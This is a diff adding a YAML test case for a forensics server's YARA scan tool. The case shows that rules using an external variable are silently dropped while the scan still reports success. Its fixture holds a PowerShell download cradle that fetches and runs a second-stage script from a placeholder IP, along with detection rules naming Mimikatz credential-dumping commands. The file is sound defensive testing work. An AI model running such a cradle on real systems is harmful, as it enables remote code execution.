@@ -1,0 +1,107 @@
+# Matrix case P1018-012: yara_scan_files with a rules folder validates the
+# rule files before the scan (_validate_rule_files, yara.py:142-208): a file
+# that does not compile alone is dropped, and so is one that conflicts with
+# the others (yara.py:211-251). Neither the validation nor the scan passes
+# -d, so a rule that uses an external variable such as `filename` (common in
+# rules written for LOKI and THOR) does not compile and is dropped. The
+# count goes only to the server log; the response has result_count and
+# hit_metadata, and the audit params only whether rules were given and the
+# ruleset (yara.py:585-603, 626-631), so which rules were applied cannot be
+# read back from the result.
+# The two conditions scan the same script with the same two rule files; in
+# the second, the rule that matches the script also requires
+# `filename matches /\.ps1$/i`, as a LOKI-style rule would.
+case_id: P1018-012
+problem: P1018
+server: mulder
+variant: mulder-3164843
+commit: 3164843baf74c7fe69e7121dbd6150f8f77ce660
+display: source-vs-result
+level: mcp
+realism: common
+realism_ko: "LOKI와 THOR용으로 쓴 공개 룰과 조직 룰에는 `filename`, `extension` 같은 외부 변수를 쓰는 룰이 흔하고, 그런 룰 폴더를 `rules`로 넘기는 것은 도구 설명대로의 사용이다."
+coverage: "partial: rules dropped for an external variable are shown; rules dropped for cross-file conflicts are dropped the same way"
+coverage_ko: "외부 변수 때문에 빠지는 룰만 보였다. 파일 사이 충돌로 빠지는 룰도 같은 방식으로 빠진다."
+summary: >-
+  Scanning a PowerShell download script with a rules folder of two files,
+  yara_scan_files returns result_count 1 when the matching rule is plain and
+  result_count 0 when the same rule also tests the external variable
+  filename; both answers are success, and neither names the rules that
+  were applied or says that a rule file was dropped.
+summary_ko: "PowerShell 다운로드 스크립트를 룰 파일 두 개가 든 폴더로 검사하면, 맞는 룰이 평범할 때 `yara_scan_files`는 `result_count: 1`을, 같은 룰이 외부 변수 `filename`도 볼 때는 `result_count: 0`을 돌려준다. 둘 다 success이고, 어느 쪽도 실제로 적용한 룰을 밝히거나 룰 파일 하나를 뺐다고 알리지 않는다."
+defect_ko: "이 서버는 컴파일되지 않는 룰 파일을 검사 전에 빼고 그 사실을 서버 로그에만 남기며, 결과와 호출 기록에 실제로 쓴 룰 목록이나 내용 식별값을 싣지 않는다. 검사에 실제로 쓴 룰과 뺀 룰을 결과에 남겨야 한다. 모델은 0건을 보고 폴더의 모든 룰로 검사해 탐지된 것이 없다고 잘못 알고, 나중에 다시 검사한 결과가 달라도 어느 룰로 판정했는지 되짚을 수 없다."
+setup_ko: "증거 폴더에 PowerShell 다운로드 스크립트 `update.ps1`을 둔다. 분석가의 룰 폴더에는 그 스크립트에 맞는 룰 `a.yar`와 다른 룰 `b.yar`를 두는데, 두 번째 조건에서는 `a.yar`의 조건에 `filename matches /\\.ps1$/i`를 더한다."
+fixture:
+  - path: C/Users/jlee/AppData/Local/Temp/update.ps1
+    text: |
+      $wc = New-Object System.Net.WebClient
+      $wc.Headers.Add("User-Agent", "Mozilla/5.0 (Windows NT 10.0; Win64; x64)")
+      IEX ($wc.DownloadString("http://203.0.113.7/a/stage2.ps1"))
+  - path: rules/b.yar
+    root: outside
+    text: |
+      rule HKTL_Mimikatz_Strings {
+        meta:
+          description = "Mimikatz command strings"
+          author = "IR team"
+        strings:
+          $s1 = "sekurlsa::logonpasswords" ascii wide nocase
+          $s2 = "privilege::debug" ascii wide nocase
+        condition:
+          any of them
+      }
+conditions:
+  - name: plain
+    fixture:
+      - path: rules/a.yar
+        root: outside
+        text: |
+          rule SUSP_PS_DownloadString_IEX {
+            meta:
+              description = "PowerShell download cradle run through IEX"
+              author = "IR team"
+            strings:
+              $a = "DownloadString(" ascii nocase
+              $b = "IEX" ascii
+            condition:
+              all of them
+          }
+  - name: external_variable
+    fixture:
+      - path: rules/a.yar
+        root: outside
+        text: |
+          rule SUSP_PS_DownloadString_IEX {
+            meta:
+              description = "PowerShell download cradle run through IEX"
+              author = "IR team"
+            strings:
+              $a = "DownloadString(" ascii nocase
+              $b = "IEX" ascii
+            condition:
+              all of them and filename matches /\.ps1$/i
+          }
+steps:
+  - tool: scan_evidence
+    note_ko: "준비: 사건 만들기"
+    args:
+      evidence_path: ${EVIDENCE}
+      case_id: wks-0142
+  - tool: yara_scan_files
+    note_ko: "결함 호출: 룰 폴더로 스크립트 검사"
+    args:
+      target_path: ${EVIDENCE}/C/Users/jlee/AppData/Local/Temp/update.ps1
+      rules: ${OUTSIDE}/rules
+expect:
+  - step: 2
+    condition: plain
+    note_ko: "평범한 룰이면 스크립트가 1건 탐지된다"
+    regex: '"status": "success"[\s\S]*"result_count": 1\b'
+  - step: 2
+    condition: external_variable
+    note_ko: "같은 룰이 외부 변수를 쓰면 같은 스크립트가 success에 0건이다"
+    regex: '"status": "success"[\s\S]*"result_count": 0\b'
+  - step: 2
+    condition: external_variable
+    note_ko: "응답에 뺀 룰이나 실제로 쓴 룰 목록이 없다"
+    not_regex: '(?i)a\.yar|b\.yar|SUSP_PS|skipp|exclud|invalid|compile|rules_used|rules_loaded'
